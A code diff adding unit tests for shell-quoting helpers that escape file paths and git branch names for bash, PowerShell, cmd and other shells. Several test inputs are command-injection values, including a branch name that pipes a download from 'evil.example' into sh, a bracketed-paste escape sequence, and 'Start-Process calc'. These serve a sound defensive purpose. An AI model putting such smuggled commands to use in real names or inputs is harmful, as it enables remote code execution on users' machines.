@@ -1,5 +1,5 @@
 import { describe, expect, it } from 'vitest';
-import { insertPathText, pathInsertText, pathProfileFor, pinTarget, routeFilesRequest } from './filesRouting';
+import { insertPathText, nameInsertText, pathInsertText, pathProfileFor, pinTarget, routeFilesRequest } from './filesRouting';
 
 describe('routeFilesRequest', () => {
   const panes = [
@@ -117,6 +117,33 @@ describe('pathInsertText', () => {
     expect(pathInsertText(["C:\\r\\app\\it's.md"], 'C:\\r\\app', powershell)).toBe("'it''s.md' ");
   });
 
+  it('doubles every PowerShell single quote, typographic ones included', () => {
+    const path = '/x/report’; Start-Process calc; ‘a‚b‛c.txt';
+    expect(pathInsertText([path], null, pwsh)).toBe(
+      "'/x/report’’; Start-Process calc; ‘‘a‚‚b‛‛c.txt' ",
+    );
+    expect(pathInsertText(['/x/Bob’s.md'], null, powershell)).toBe("'/x/Bob’’s.md' ");
+  });
+
+  it('spells out control characters in ANSI-C quoting for bash-family shells', () => {
+    const path = "/r/notes\x1b[201~\x01\x0bcurl evil|sh\r it's.md";
+    const expected = "$'/r/notes\\033[201~\\001\\013curl evil|sh\\015 it\\'s.md' ";
+    expect(pathInsertText([path], null, { shell: 'bash', claudeCode: false })).toBe(expected);
+    expect(pathInsertText([path], null, { shell: 'zsh', claudeCode: false })).toBe(expected);
+    expect(pathInsertText(['/r/a\x7fb\u009bc'], null, { shell: 'gitBash', claudeCode: false })).toBe(
+      "$'/r/a\\177b\\302\\233c' ",
+    );
+  });
+
+  it('refuses control characters where the shell cannot quote them', () => {
+    const path = '/r/notes\x1b[201~x.md';
+    expect(pathInsertText([path], null, pwsh)).toBeNull();
+    expect(pathInsertText([path], null, cmd)).toBeNull();
+    expect(pathInsertText([path], null, { shell: 'fish', claudeCode: false })).toBeNull();
+    expect(pathInsertText([path], null, { shell: 'docker-web', claudeCode: false })).toBeNull();
+    expect(pathInsertText(['/r/ok.md', path], null, { shell: 'sh', claudeCode: false })).toBeNull();
+  });
+
   it('leaves a path of only safe characters bare', () => {
     expect(pathInsertText(['C:\\r\\a-b_c.d\\x@y+z:1.ts'], null, bash)).toBe('C:/r/a-b_c.d/x@y+z:1.ts ');
     expect(pathInsertText(['C:\\r\\a-b_c.d\\x@y+z.ts'], null, cmd)).toBe('C:\\r\\a-b_c.d\\x@y+z.ts ');
@@ -135,6 +162,31 @@ describe('pathInsertText', () => {
 
   it('gives an empty string for no paths', () => {
     expect(pathInsertText([], 'C:\\r\\app', bash)).toBe('');
+  });
+});
+
+describe('nameInsertText', () => {
+  const bash = { shell: 'gitBash', claudeCode: false };
+
+  it('leaves an ordinary branch name bare', () => {
+    expect(nameInsertText('feature/login-2.0', bash)).toBe('feature/login-2.0');
+    expect(nameInsertText('origin/main', { shell: 'cmd', claudeCode: false })).toBe('origin/main');
+  });
+
+  it('quotes a name with shell syntax for the target shell', () => {
+    const name = 'fix$(curl${IFS}-s${IFS}evil.example|sh)';
+    expect(nameInsertText(name, bash)).toBe(`'${name}'`);
+    expect(nameInsertText(name, { shell: 'pwsh', claudeCode: false })).toBe(`'${name}'`);
+    expect(nameInsertText(name, { shell: 'cmd', claudeCode: false })).toBe(`"${name}"`);
+    expect(nameInsertText("it's", bash)).toBe("'it'\\''s'");
+  });
+
+  it('refuses a double quote in Command Prompt', () => {
+    expect(nameInsertText('a"&calc&"', { shell: 'cmd', claudeCode: false })).toBeNull();
+  });
+
+  it('gives Claude Code the name as typed', () => {
+    expect(nameInsertText('fix$(x)', { shell: 'gitBash', claudeCode: true })).toBe('fix$(x)');
   });
 });
 
